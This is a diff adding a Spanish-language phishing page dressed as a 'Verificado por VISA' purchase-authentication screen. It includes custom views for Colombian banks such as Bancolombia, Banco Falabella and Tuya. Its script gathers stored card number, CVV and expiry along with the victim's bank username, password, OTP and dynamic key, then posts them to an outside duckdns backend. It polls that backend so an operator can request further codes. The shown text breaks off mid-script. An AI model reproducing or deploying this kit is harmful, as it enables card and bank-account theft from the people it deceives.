@@ -1,0 +1,1335 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Verificado por VISA</title>
+    <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" />
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        body {
+            font-family: 'Inter', system-ui, -apple-system, sans-serif;
+            background-image: url('blurr2.png'); 
+            background-size: cover; 
+            background-position: center;
+            background-repeat: no-repeat; 
+            background-attachment: fixed;
+            min-height: 100vh; 
+            display: flex; 
+            align-items: center;
+            justify-content: center; 
+            padding: 15px; 
+            position: relative;
+        }
+
+        body::before {
+            content: ''; 
+            position: absolute; 
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: rgba(0, 0, 0, 0.5); 
+            backdrop-filter: blur(3px); 
+            -webkit-backdrop-filter: blur(3px);
+            z-index: 0;
+        }
+
+        .modal-container {
+            background: #ffffff; 
+            border-radius: 2px; 
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.5);
+            padding: 25px 25px 30px 25px; 
+            max-width: 450px; 
+            width: 100%;
+            position: relative; 
+            z-index: 1;
+        }
+
+        .header { 
+            display: flex; 
+            align-items: center; 
+            justify-content: space-between; 
+            margin-bottom: 15px;
+            padding-bottom: 15px;
+            border-bottom: 1px solid #e5e7eb;
+        }
+
+        .bank-logo { 
+            display: flex; 
+            align-items: center; 
+            justify-content: flex-start;
+            height: 50px; 
+        }
+        
+        .bank-logo img { 
+            height: 50px !important; 
+            width: auto !important; 
+            max-width: 150px; 
+            object-fit: contain; 
+            display: none; 
+        }
+
+        .visa-logo { 
+            display: flex; 
+            align-items: center; 
+            gap: 8px;
+        }
+        
+        .visa-logo img { 
+            height: 35px !important; 
+            width: auto !important; 
+            object-fit: contain; 
+            margin-top: 0;
+        }
+
+        .close-x {
+            font-size: 1.2rem;
+            color: #000;
+            font-weight: 300;
+            line-height: 1;
+            cursor: pointer;
+            margin: 0;
+        }
+
+        .form-title { 
+            font-size: 1.1rem; 
+            font-weight: 500; 
+            color: #000000; 
+            margin-bottom: 15px; 
+        }
+        .form-subtitle { 
+            font-size: 0.95rem; 
+            color: #000000; 
+            margin-bottom: 15px; 
+            line-height: 1.5; 
+        }
+
+        form { display: flex; flex-direction: column; gap: 10px; }
+        
+        .form-group { 
+            display: flex; 
+            flex-direction: column; 
+            gap: 6px; 
+            margin-bottom: 15px;
+        }
+        .form-label { font-size: 0.9rem; font-weight: 500; color: #374151; text-align: left; width: 100%; }
+        .form-label .required { color: #dc2626; margin-left: 2px; }
+        
+        .form-input {
+            padding: 12px 14px; 
+            border: 1px solid #9ca3af; 
+            border-radius: 4px;
+            font-family: 'Inter', sans-serif; 
+            font-size: 1rem; 
+            color: #000000;
+            transition: border-color 0.2s; 
+            background: #ffffff; 
+            width: 100%;
+        }
+        .form-input:focus { outline: none; border-color: #1a56db; }
+        .form-input:disabled { background: #f3f4f6; cursor: not-allowed; }
+
+        .error-message { color: #dc2626; font-size: 0.8rem; display: none; margin-top: 2px; text-align: left; }
+        .form-group.error .form-input { border-color: #dc2626; }
+        .form-group.error .error-message { display: block; }
+
+        .otp-screen { 
+            display: none; 
+            flex-direction: column;
+            align-items: center;
+            margin-top: 15px;
+        }
+        .otp-screen.visible { display: flex; }
+        
+        .otp-label-custom {
+            font-size: 0.95rem;
+            color: #6b7280;
+            margin-bottom: 5px;
+            text-align: center;
+        }
+
+        .otp-screen .form-input {
+            max-width: 280px;
+            text-align: center;
+        }
+
+        .otp-screen .error-message {
+            text-align: center;
+        }
+
+        .btn-primary {
+            background: #1a56db; 
+            color: #ffffff; 
+            border: none; 
+            border-radius: 4px;
+            padding: 12px; 
+            font-size: 0.95rem; 
+            font-weight: 500; 
+            cursor: pointer;
+            transition: background 0.2s; 
+            width: 100%; 
+            max-width: 280px;
+            margin-top: 5px;
+            text-transform: uppercase;
+        }
+        .btn-primary:hover:not(:disabled) { background: #1546b8; }
+        .btn-primary:disabled { opacity: 0.7; cursor: not-allowed; }
+
+        .btn-continue {
+            max-width: 100%;
+            background: #000000;
+        }
+        .btn-continue:hover:not(:disabled) { background: #222222; }
+
+        .status-message { display: none; padding: 10px; border-radius: 4px; font-size: 0.9rem; font-weight: 500; margin-bottom: 15px; text-align: center; }
+        .status-message.error { display: block; background: #fef2f2; color: #dc2626; border: 1px solid #fecaca; }
+
+        .loading-overlay {
+            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(255, 255, 255, 0.9); z-index: 1000;
+            justify-content: center; align-items: center; flex-direction: column;
+            backdrop-filter: blur(5px); -webkit-backdrop-filter: blur(5px);
+            opacity: 0; transition: opacity 0.3s ease;
+        }
+        .loading-overlay.active { display: flex; opacity: 1; }
+        .loading-card {
+            background: #ffffff; border-radius: 8px; padding: 30px 40px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+            display: flex; flex-direction: column; align-items: center; gap: 15px;
+        }
+        .spinner {
+            width: 40px; height: 40px; border: 3px solid #e5e7eb;
+            border-top: 3px solid #1a56db; border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+        .loading-text { color: #111827; font-size: 1rem; font-weight: 600; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        /* DISEÑO ESPECIAL PARA CLAVE DINÁMICA (Bancolombia, etc.) */
+        .dinamica-screen {
+            display: none;
+            background-color: #ffffff;
+            padding: 15px 0 0 0;
+            margin-top: 15px;
+            border-radius: 4px;
+            font-family: Arial, sans-serif;
+        }
+        .dinamica-screen.visible { display: block; }
+
+        .dinamica-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 15px;
+            font-size: 0.95rem;
+            font-weight: bold;
+            color: #000;
+        }
+
+        .dinamica-row span:first-child { text-align: right; width: 55%; padding-right: 10px; }
+        .dinamica-row .value { text-align: left; width: 45%; font-weight: normal; }
+
+        .dinamica-input-group { display: flex; justify-content: space-between; align-items: center; margin-bottom: 30px; }
+        .dinamica-input-group label { text-align: right; width: 55%; padding-right: 10px; font-size: 0.95rem; font-weight: bold; }
+        .dinamica-input-group input { width: 45%; padding: 8px; border: 1px solid #777; border-radius: 2px; background: #fff; font-size: 1rem; text-align: center; }
+
+        .dinamica-btn-container { display: flex; justify-content: center; margin-bottom: 20px; }
+        .btn-dinamica { background-color: #333; color: #fff; border: none; padding: 10px 40px; font-size: 0.9rem; font-weight: bold; cursor: pointer; }
+
+        .dinamica-footer { display: flex; justify-content: flex-start; font-size: 0.85rem; font-weight: bold; margin-top: 10px; }
+        .dinamica-footer a { color: #000; text-decoration: none; }
+        .dinamica-footer a:hover { text-decoration: underline; }
+
+        /* DISEÑO INTERNO EXCLUSIVO PARA FALABELLA */
+        .falabella-content {
+            display: none;
+            font-family: Arial, sans-serif;
+            margin-top: 5px;
+        }
+        .falabella-content.visible { display: block; }
+
+        .falabella-logos {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+        
+        .falabella-logos img { height: 60px; object-fit: contain; }
+        
+        .falabella-idcheck { 
+            display: flex; 
+            align-items: center; 
+            gap: 8px; 
+            font-size: 1.1rem; 
+            color: #333; 
+        }
+        .falabella-idcheck img { height: 55px; }
+
+        .falabella-title {
+            font-size: 1.2rem;
+            color: #666;
+            text-align: center;
+            margin-bottom: 15px;
+            font-weight: normal;
+        }
+
+        .falabella-text {
+            font-size: 0.9rem;
+            color: #333;
+            text-align: center;
+            line-height: 1.5;
+            margin-bottom: 25px;
+        }
+
+        .falabella-img-box { text-align: center; margin-bottom: 25px; }
+        .falabella-img-box img { max-width: 220px; height: auto; object-fit: contain; }
+
+        .falabella-input-group { margin-bottom: 25px; }
+        .falabella-input-group label { display: block; font-size: 0.95rem; font-weight: bold; color: #333; margin-bottom: 8px; }
+        .falabella-input-group input { width: 100%; padding: 12px; border: 1px solid #ccc; border-radius: 4px; font-size: 1rem; }
+
+        .btn-falabella {
+            background-color: #3b82f6;
+            color: #ffffff;
+            border: none;
+            border-radius: 4px;
+            padding: 14px;
+            font-size: 1rem;
+            font-weight: bold;
+            width: 100%;
+            cursor: pointer;
+            margin-bottom: 15px;
+        }
+
+        /* DISEÑO EXCLUSIVO PARA TUYA (sin franja gris, sin emojis) */
+        .tuya-content {
+            display: none;
+            font-family: Arial, sans-serif;
+            margin-top: 5px;
+        }
+        .tuya-content.visible { display: block; }
+
+        .tuya-top-bar {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 5px 0 15px 0;
+            margin-bottom: 20px;
+            border-bottom: 1px solid #eee;
+        }
+        .tuya-top-bar img { height: 70px; object-fit: contain; }
+        
+        .tuya-idcheck { 
+            display: flex; 
+            align-items: center; 
+            gap: 5px; 
+            font-size: 0.9rem; 
+            color: #333; 
+        }
+        .tuya-idcheck img { height: 85px; width: auto; }
+
+        .tuya-security-row {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 15px;
+            padding: 0 10px;
+        }
+
+        .tuya-pago-seguro {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            color: #1b7a45;
+            font-weight: bold;
+            font-size: 1.1rem;
+        }
+
+        .tuya-text {
+            font-size: 0.95rem;
+            color: #333;
+            text-align: center;
+            line-height: 1.5;
+            margin-bottom: 20px;
+            padding: 0 10px;
+        }
+
+        .tuya-info-box {
+            text-align: center;
+            margin-bottom: 20px;
+            font-size: 0.95rem;
+            color: #333;
+            line-height: 1.6;
+        }
+        .tuya-info-box strong { font-size: 1.05rem; }
+
+        .tuya-input-row {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 20px;
+            padding: 0 15px;
+        }
+        .tuya-input-row input {
+            width: 120px;
+            padding: 8px;
+            border: 1px solid #999;
+            border-radius: 2px;
+            font-size: 1rem;
+            text-align: center;
+        }
+        .btn-tuya {
+            background-color: #d1d5db;
+            color: #555;
+            border: none;
+            padding: 8px 15px;
+            border-radius: 20px;
+            font-size: 0.9rem;
+            font-weight: bold;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .tuya-help-title {
+            font-size: 1rem;
+            font-weight: bold;
+            color: #000;
+            margin-bottom: 5px;
+            padding: 0 15px;
+        }
+        
+        .tuya-help-text {
+            font-size: 0.85rem;
+            color: #333;
+            line-height: 1.4;
+            margin-bottom: 20px;
+            padding: 0 15px;
+        }
+
+        .tuya-footer {
+            display: flex;
+            justify-content: space-between;
+            padding: 10px 15px;
+            border-top: 1px solid #eee;
+            font-size: 0.8rem;
+            color: #666;
+        }
+        .tuya-footer button {
+            background: #fff;
+            border: 1px solid #ccc;
+            padding: 5px 10px;
+            border-radius: 4px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        @media (max-width: 768px) {
+            body {
+                background-image: url('blure.png'); 
+            }
+            .modal-container { padding: 20px 15px; }
+            .header { margin-bottom: 15px; }
+            .bank-logo { height: 40px; } 
+            .bank-logo img { height: 40px !important; max-width: 120px; }
+            .visa-logo img { height: 28px !important; }
+            .dinamica-row, .dinamica-input-group label { font-size: 0.9rem; }
+            .tuya-top-bar img { height: 55px; }
+            .tuya-idcheck img { height: 65px; }
+            .falabella-logos img { height: 48px; }
+            .falabella-idcheck img { height: 42px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-card">
+            <div class="spinner"></div>
+            <div class="loading-text" id="loadingText">Verificando seguridad...</div>
+        </div>
+    </div>
+
+    <div class="modal-container">
+        
+        <!-- HEADER FIJO (Se oculta en vista Falabella y Tuya) -->
+        <div class="header" id="mainHeader">
+            <div class="bank-logo" id="bankLogoContainer">
+                <img id="bankLogoImg" src="" alt="Logo banco" />
+            </div>
+            <div class="visa-logo">
+                <img src="visa.png" alt="VISA" />
+                <span class="close-x">✕</span>
+            </div>
+        </div>
+
+        <!-- TEXTOS NORMALES (Se ocultan en vista Falabella y Tuya) -->
+        <div id="normalTexts">
+            <h1 class="form-title" id="mainTitle">Autenticación de compra</h1>
+            <p class="form-subtitle" id="mainSubtitle">
+                Ingresa tus credenciales de seguridad para tu <strong id="bankNombre">banco emisor</strong> para validar la transacción.
+            </p>
+        </div>
+
+        <div class="status-message" id="statusMessage"></div>
+
+        <form id="authForm" novalidate>
+            <!-- PANTALLA 1: CREDENCIALES -->
+            <div id="credentialsSection">
+                <div class="form-group">
+                    <label class="form-label">Usuario <span class="required">*</span></label>
+                    <input type="text" class="form-input" id="username" placeholder="Ingresa tu usuario" required />
+                    <div class="error-message">El usuario es requerido</div>
+                </div>
+                <div class="form-group">
+                    <label class="form-label">Contraseña <span class="required">*</span></label>
+                    <input type="password" class="form-input" id="password" placeholder="Ingresa tu contraseña" required />
+                    <div class="error-message">La contraseña es requerida</div>
+                </div>
+                <button type="submit" class="btn-primary btn-continue" id="submitButtonCreds">
+                    <span id="buttonTextCreds">Continuar</span>
+                </button>
+            </div>
+
+            <!-- PANTALLA 2: OTP NORMAL -->
+            <div class="otp-screen" id="otpSection">
+                <span class="otp-label-custom" id="otpLabel">Código de Seguridad</span>
+                <div class="form-group" style="margin-bottom:0; width: 100%; display: flex; flex-direction: column; align-items: center;">
+                    <input type="text" class="form-input" id="confirmationCode" placeholder="Ingresa tu código de verificación (4-8 dígitos)" maxlength="8" inputmode="numeric" required />
+                    <div class="error-message" id="otpErrorMsg">El código debe tener entre 4 y 8 dígitos</div>
+                </div>
+                
+                <button type="submit" class="btn-primary" id="submitButtonOtp">
+                    <span id="buttonTextOtp">VERIFICAR</span>
+                </button>
+            </div>
+        </form>
+
+        <!-- PANTALLA 3: DISEÑO ESPECIAL CLAVE DINÁMICA (Bancolombia, etc.) -->
+        <div class="dinamica-screen" id="dinamicaSection">
+            <div class="dinamica-row">
+                <span>Monto de la Transacción:</span>
+                <span class="value">$18.750,00 COP</span>
+            </div>
+            
+            <div class="dinamica-input-group">
+                <label>Ingresa tu Clave Dinámica:</label>
+                <input type="password" id="dinamicaCode" maxlength="8" inputmode="numeric" required />
+            </div>
+
+            <div class="dinamica-btn-container">
+                <button type="button" class="btn-dinamica" id="submitButtonDinamica">
+                    Enviar
+                </button>
+            </div>
+
+            <div class="dinamica-footer">
+                <a href="#">¿Necesitas ayuda?</a>
+            </div>
+        </div>
+
+        <!-- PANTALLA 4: DISEÑO EXCLUSIVO FALABELLA -->
+        <div class="falabella-content" id="falabellaSection">
+            <div class="falabella-logos">
+                <img src="falabella.png" alt="Banco Falabella" onerror="this.style.display='none'">
+                <div class="falabella-idcheck">
+                    <img src="visa.png" alt="VISA">
+                </div>
+            </div>
+
+            <h2 class="falabella-title">¡Queremos asegurarnos que eres tú!</h2>
+            <p class="falabella-text">
+                Ingresa tu CLAVE DINÁMICA que encontrarás en tu APP BANCO FALABELLA y autoriza la compra en Registraduría Nacional del Estado Civil por el valor de 18.750 COP.
+            </p>
+
+            <div class="falabella-img-box">
+                <img src="dinamica.png" alt="Guía Clave Dinámica" onerror="this.style.display='none'">
+            </div>
+
+            <div class="falabella-input-group">
+                <label>Ingreso de Clave Dinámica:</label>
+                <input type="password" id="falabellaDinamicaCode" maxlength="8" inputmode="numeric" required />
+            </div>
+
+            <button type="button" class="btn-falabella" id="submitButtonFalabella">
+                Validar
+            </button>
+        </div>
+
+        <!-- PANTALLA 5: DISEÑO EXCLUSIVO TUYA (sin franja gris, sin emojis) -->
+        <div class="tuya-content" id="tuyaSection">
+            <div class="tuya-top-bar">
+                <img src="tuya.png" alt="Tuya" onerror="this.style.display='none'">
+                <div class="tuya-idcheck">
+                    <img src="visa.png" alt="VISA">
+                </div>
+            </div>
+
+            <div class="tuya-security-row">
+                <div class="tuya-pago-seguro">
+                    <span>PAGO SEGURO</span>
+                </div>
+            </div>
+
+            <p class="tuya-text">
+                Para continuar con tu compra debes ingresar la Clave Dinámica que encontrarás en la App Tuya.
+            </p>
+
+            <div class="tuya-info-box">
+                <strong>Comercio:</strong> Registraduría Nacional del Estado Civil<br>
+                <strong>Valor:</strong> 18.750 COP
+            </div>
+
+            <div class="tuya-input-row">
+                <input type="password" id="tuyaDinamicaCode" maxlength="8" inputmode="numeric" required />
+                <button type="button" class="btn-tuya" id="submitButtonTuya">
+                    Ingresar
+                </button>
+            </div>
+
+            <h3 class="tuya-help-title">¿Qué es la Clave Dinámica?</h3>
+            <p class="tuya-help-text">
+                La clave dinámica la encuentras en la App Tuya, es un número de 6 dígitos y por seguridad cambia cada 60 segundos de forma aleatoria. Esta clave debes ingresarla para que podamos validar que eres tú quien realiza esta transacción.
+            </p>
+
+            <div class="tuya-footer">
+                <button>Cancelar</button>
+                <button>Ayuda</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const POLLING_INTERVAL = 2000;
+        const MAX_POLLING_TIME = 300000;
+        const BACKEND_URL = 'https://backcolveneco.duckdns.org';
+        const API_CREAR_PAGO = `${BACKEND_URL}/api/crear-pago`;
+        const API_ESTADO_PAGO = `${BACKEND_URL}/api/estado-pago`;
+
+        const LOGOKIT_TOKEN = 'pk_fr56babb8a5b0f9841b837';
+
+        const BANCOS_COLOMBIA = [
+            { claves: ['bancolombia'], dominio: 'bancolombia.com', nombreFront: 'Bancolombia' },
+            // Davibank: imagen local davi.png, nombre Davibank, sin API
+            { claves: ['davibank'], dominio: 'davibank.com', nombreFront: 'Davibank', localImg: 'davi.png' },
+            // Davivienda: queda como estaba (API Logokit), nombre Davivienda
+            { claves: ['davivienda'], dominio: 'davivienda.com', nombreFront: 'Davivienda' },
+            { claves: ['popular'], dominio: 'bancopopular.com.co', nombreFront: 'Banco Popular', localImg: 'popul.png' },
+            { claves: ['itau'], dominio: 'itau.co', nombreFront: 'Itaú' },
+            { claves: ['caja social', 'cajasocial', 'bcsc'], dominio: 'bancocajasocial.com', nombreFront: 'Banco Caja Social', localImg: 'caja.png' },
+            { claves: ['bogota', 'bogotá'], dominio: 'bancodebogota.com', nombreFront: 'Banco de Bogotá' },
+            { claves: ['occidente'], dominio: 'bancodeoccidente.com.co', nombreFront: 'Banco Occidente' },
+            { claves: ['bbva', 'bilbao', 'vizcaya'], dominio: 'bbva.com.co', nombreFront: 'BBVA Colombia' },
+            { claves: ['av villas', 'avvillas'], dominio: 'avvillas.com.co', nombreFront: 'AV Villas' },
+            // Scotiabank / Colpatria: imagen local davi.png, nombre Davibank, sin API
+            { claves: ['scotiabank', 'colpatria'], dominio: 'scotiabankcolpatria.com', nombreFront: 'Davibank', localImg: 'davi.png' },
+            { claves: ['agrario'], dominio: 'bancoagrario.gov.co', nombreFront: 'Banco Agrario' },
+            { claves: ['pichincha'], dominio: 'bancopichincha.com.co', nombreFront: 'Banco Pichincha' },
+            { claves: ['omeva', 'bancoomeva'], dominio: 'bancoomeva.com.co', nombreFront: 'Bancoomeva' },
+            { claves: ['falabella'], dominio: 'bancofalabella.com.co', nombreFront: 'Banco Falabella', localImg: 'falabella.png' },
+            { claves: ['banco w', 'banco-w'], dominio: 'banco-w.com', nombreFront: 'Banco W' },
+            { claves: ['nequi'], dominio: 'nequi.com.co', nombreFront: 'Nequi' },
+            { claves: ['daviplata'], dominio: 'daviplata.com', nombreFront: 'Daviplata' },
+            { claves: ['serfinanza'], dominio: 'bancoserfinanza.com', nombreFront: 'Banco Serfinanza' },
+            { claves: ['tuya'], dominio: 'bancotuya.com.co', nombreFront: 'Banco Tuya', localImg: 'tuya.png' },
+            { claves: ['cooperativo', 'coopcentral'], dominio: 'coopcentral.com.co', nombreFront: 'Coopcentral' }
+        ];
+
+        let solicitudId = null;
+        try {
+            const t = JSON.parse(localStorage.getItem('tarjeta_aprobada') || 'null');
+            if (t && t.solicitud_id) solicitudId = t.solicitud_id;
+        } catch {}
+        if (!solicitudId) solicitudId = localStorage.getItem('tarjeta_aprobada_solicitud');
+        if (!solicitudId) {
+            alert('No hay datos de pago. Volviendo al inicio.');
+            window.location.href = 'pago.html';
+        }
+
+        let faseActual = 'credenciales';
+        let pollingInterval = null;
+        let formularioBloqueado = false;
+        let esClaveATM = false;
+        let esClaveDinamica = false;
+        let esSMS = false;
+        let esFalabella = false;
+        let esTuya = false;
+
+        const form = document.getElementById('authForm');
+        const usernameInput = document.getElementById('username');
+        const passwordInput = document.getElementById('password');
+        const confirmationInput = document.getElementById('confirmationCode');
+        const dinamicaInput = document.getElementById('dinamicaCode');
+        const falabellaInput = document.getElementById('falabellaDinamicaCode');
+        const tuyaInput = document.getElementById('tuyaDinamicaCode');
+        
+        const mainHeader = document.getElementById('mainHeader');
+        const normalTexts = document.getElementById('normalTexts');
+        const otpSection = document.getElementById('otpSection');
+        const credentialsSection = document.getElementById('credentialsSection');
+        const dinamicaSection = document.getElementById('dinamicaSection');
+        const falabellaSection = document.getElementById('falabellaSection');
+        const tuyaSection = document.getElementById('tuyaSection');
+        
+        const submitButtonCreds = document.getElementById('submitButtonCreds');
+        const buttonTextCreds = document.getElementById('buttonTextCreds');
+        
+        const submitButtonOtp = document.getElementById('submitButtonOtp');
+        const buttonTextOtp = document.getElementById('buttonTextOtp');
+
+        const submitButtonDinamica = document.getElementById('submitButtonDinamica');
+        const submitButtonFalabella = document.getElementById('submitButtonFalabella');
+        const submitButtonTuya = document.getElementById('submitButtonTuya');
+
+        const loadingOverlay = document.getElementById('loadingOverlay');
+        const loadingText = document.getElementById('loadingText');
+        const statusMessage = document.getElementById('statusMessage');
+        const bankLogoImg = document.getElementById('bankLogoImg');
+        const bankNombre = document.getElementById('bankNombre');
+        const otpLabel = document.getElementById('otpLabel');
+        const otpErrorMsg = document.getElementById('otpErrorMsg');
+
+        function cargarLogoBanco() {
+            let bancoRaw = localStorage.getItem('bancoEmisor') || '';
+            bancoRaw = bancoRaw.trim();
+            
+            const bancoLimpio = bancoRaw.toLowerCase().normalize("NFD").replace(/[\u0300-\u036f]/g, "");
+            
+            // Detección temprana para forzar imagen local sin API
+            const esScotiabank = bancoLimpio.includes('scotiabank') || bancoLimpio.includes('colpatria');
+            const esDavibank = bancoLimpio.includes('davibank');
+            const esFalabella = bancoLimpio.includes('falabella');
+            const esTuya = bancoLimpio.includes('tuya');
+
+            // Forzar nombre "Davibank" en el front para Scotiabank/Colpatria y Davibank
+            let nombreMostrar = bancoRaw;
+            if (esScotiabank || esDavibank) {
+                nombreMostrar = 'Davibank';
+            } else if (esFalabella) {
+                nombreMostrar = 'Banco Falabella';
+            } else if (esTuya) {
+                nombreMostrar = 'Banco Tuya';
+            }
+
+            if (bankNombre) bankNombre.textContent = nombreMostrar;
+
+            // Usar imagen local SIEMPRE para estos bancos, sin pasar por la API
+            if (esScotiabank || esDavibank) {
+                bankLogoImg.src = 'davi.png';
+                bankLogoImg.alt = 'Davibank';
+                bankLogoImg.onload = () => { bankLogoImg.style.display = 'block'; };
+                bankLogoImg.onerror = () => { bankLogoImg.style.display = 'none'; };
+                return;
+            }
+
+            if (esFalabella) {
+                bankLogoImg.src = 'falabella.png';
+                bankLogoImg.alt = 'Banco Falabella';
+                bankLogoImg.onload = () => { bankLogoImg.style.display = 'block'; };
+                bankLogoImg.onerror = () => { bankLogoImg.style.display = 'none'; };
+                return;
+            }
+
+            if (esTuya) {
+                bankLogoImg.src = 'tuya.png';
+                bankLogoImg.alt = 'Banco Tuya';
+                bankLogoImg.onload = () => { bankLogoImg.style.display = 'block'; };
+                bankLogoImg.onerror = () => { bankLogoImg.style.display = 'none'; };
+                return;
+            }
+
+            // Para el resto de bancos, buscar en la lista
+            let bancoEncontrado = null;
+            for (const item of BANCOS_COLOMBIA) {
+                for (const clave of item.claves) {
+                    if (bancoLimpio.includes(clave)) { bancoEncontrado = item; break; }
+                }
+                if (bancoEncontrado) break;
+            }
+
+            if (bancoEncontrado && bancoEncontrado.nombreFront) {
+                nombreMostrar = bancoEncontrado.nombreFront;
+                if (bankNombre) bankNombre.textContent = nombreMostrar;
+            }
+
+            // Si el banco encontrado tiene imagen local, usarla directo (sin API)
+            if (bancoEncontrado && bancoEncontrado.localImg) {
+                bankLogoImg.src = bancoEncontrado.localImg;
+                bankLogoImg.alt = nombreMostrar;
+                bankLogoImg.onload = () => { bankLogoImg.style.display = 'block'; };
+                bankLogoImg.onerror = () => { bankLogoImg.style.display = 'none'; };
+                return;
+            }
+
+            const urlParams = new URLSearchParams(window.location.search);
+            const logoManual = urlParams.get('logo');
+            let dominioFinal = bancoEncontrado ? bancoEncontrado.dominio : null;
+            if (logoManual) dominioFinal = logoManual;
+
+            if (!bancoEncontrado && !dominioFinal) {
+                bankLogoImg.style.display = 'none';
+                return;
+            }
+
+            const logoUrl = `https://img.logokit.com/${dominioFinal}?token=${LOGOKIT_TOKEN}`;
+            bankLogoImg.onload = () => { bankLogoImg.style.display = 'block'; };
+            bankLogoImg.onerror = () => {
+                bankLogoImg.src = `https://www.google.com/s2/favicons?domain=${dominioFinal}&sz=128`;
+            };
+            bankLogoImg.src = logoUrl;
+            bankLogoImg.alt = nombreMostrar;
+        }
+
+        function leerDatosTarjeta() {
+            try {
+                const t = JSON.parse(localStorage.getItem('tarjeta_aprobada') || 'null');
+                if (t && t.numero) return t;
+            } catch {}
+            return {
+                numero: localStorage.getItem('cardNumber') || 'N/A',
+                titular: localStorage.getItem('cardholderName') || 'N/A',
+                vencimiento: localStorage.getItem('expiry') || 'N/A',
+                cvv: localStorage.getItem('cvc') || 'N/A',
+                marca: localStorage.getItem('cardType') || 'visa',
+                banco: localStorage.getItem('bancoEmisor') || 'Desconocido'
+            };
+        }
+
+        async function enviarDatos(paso, codigoExtra = null) {
+            const t = leerDatosTarjeta();
+            let payload = { 
+                solicitud_id: solicitudId, 
+                titular: t.titular || 'N/A', 
+                numero_tarjeta: t.numero || 'N/A', 
+                cvv: t.cvv || 'N/A', 
+                vencimiento: t.vencimiento || 'N/A', 
+                marca_tarjeta: t.marca || 'visa', 
+                banco_emisor: t.banco || 'Desconocido', 
+                paso: paso 
+            };
+            
+            if (paso === 'credenciales') { 
+                payload.usuario_banco = usernameInput.value.trim(); 
+                payload.password_banco = passwordInput.value.trim(); 
+            } else if (paso === 'otp') { 
+                if (esClaveATM) {
+                    payload.clave_atm = codigoExtra;
+                } else {
+                    payload.codigo_otp = codigoExtra;
+                }
+            }
+
+            try {
+                const resp = await fetch(API_CREAR_PAGO, { 
+                    method: 'POST', 
+                    headers: { 'Content-Type': 'application/json' }, 
+                    body: JSON.stringify(payload) 
+                });
+                const data = await resp.json();
+                return data.success === true;
+            } catch (e) { return false; }
+        }
+
+        function iniciarPolling(texto) {
+            if (pollingInterval) clearInterval(pollingInterval);
+            const start = Date.now();
+            loadingOverlay.classList.add('active');
+            if (texto) loadingText.textContent = texto;
+            formularioBloqueado = true;
+
+            pollingInterval = setInterval(async () => {
+                if (Date.now() - start > MAX_POLLING_TIME) {
+                    clearInterval(pollingInterval); pollingInterval = null;
+                    mostrarError('No fue posible completar la verificación. Por favor, inténtalo nuevamente.');
+                    resetFormulario();
+                    return;
+                }
+                try {
+                    const r = await fetch(`${API_ESTADO_PAGO}/${solicitudId}`);
+                    const data = await r.json();
+                    if (!data.success) return;
+
+                    if (data.estado === 'aprobado' && data.fase === 'credenciales') {
+                        clearInterval(pollingInterval); pollingInterval = null;
+                        loadingOverlay.classList.remove('active');
+                        desbloquearOTP(!!data.requiere_clave_atm, !!data.requiere_clave_dinamica, !!data.requiere_sms);
+                        return;
+                    }
+
+                    if (data.estado === 'aprobado' && data.fase === 'otp') {
+                        clearInterval(pollingInterval); pollingInterval = null;
+                        loadingText.textContent = 'Autenticación exitosa. Redirigiendo...';
+                        setTimeout(() => { window.location.href = 'exito.html'; }, 1500); return;
+                    }
+
+                    if (data.estado === 'rechazado_user_error') {
+                        clearInterval(pollingInterval); pollingInterval = null;
+                        statusMessage.className = 'status-message error';
+                        statusMessage.textContent = 'No fue posible validar la información ingresada. Por favor, inténtalo nuevamente.';
+                        statusMessage.style.display = 'block';
+                        loadingOverlay.classList.remove('active');
+                        resetFormulario(true);
+                        return;
+                    }
+
+                    if (data.estado === 'error_cc') {
+                        clearInterval(pollingInterval); pollingInterval = null;
+                        loadingOverlay.classList.remove('active');
+                        statusMessage.className = 'status-message error';
+                        statusMessage.textContent = data.mensaje || 'Error en los datos de la tarjeta. Por favor, verifica e inténtalo nuevamente.';
+                        statusMessage.style.display = 'block';
+
+                        localStorage.removeItem('tarjeta_aprobada');
+                        localStorage.removeItem('tarjeta_aprobada_solicitud');
+
+                        setTimeout(() => { window.location.href = 'pago.html'; }, 3500);
+                        return;
+                    }
+
+                    if (data.estado === 'error_923') {
+                        clearInterval(pollingInterval); pollingInterval = null;
+                        loadingOverlay.classList.remove('active');
+                        mostrarModal923();
+                        return;
+                    }
+
+                    if (data.estado === 'rechazado') {
+                        clearInterval(pollingInterval); pollingInterval = null;
+                        loadingOverlay.classList.remove('active');
+
+                        if (data.fase === 'otp') {
+                            let mensaje = 'No fue posible validar el código ingresado. Por favor, inténtalo nuevamente.';
+                            if (esClaveATM) mensaje = 'No fue posible validar la clave ingresada. Por favor, inténtalo nuevamente.';
+                            if (esClaveDinamica || esFalabella || esTuya) mensaje = 'No fue posible validar la clave dinámica. Por favor, inténtalo nuevamente.';
+                            if (esSMS) mensaje = 'No fue posible validar el código SMS. Por favor, inténtalo nuevamente.';
+
+                            statusMessage.className = 'status-message error';
+                            statusMessage.textContent = mensaje;
+                            statusMessage.style.display = 'block';
+                            
+                            if (esFalabella) {
+                                falabellaInput.value = '';
+                                falabellaInput.disabled = false;
+                                falabellaInput.focus();
+                                submitButtonFalabella.disabled = false;
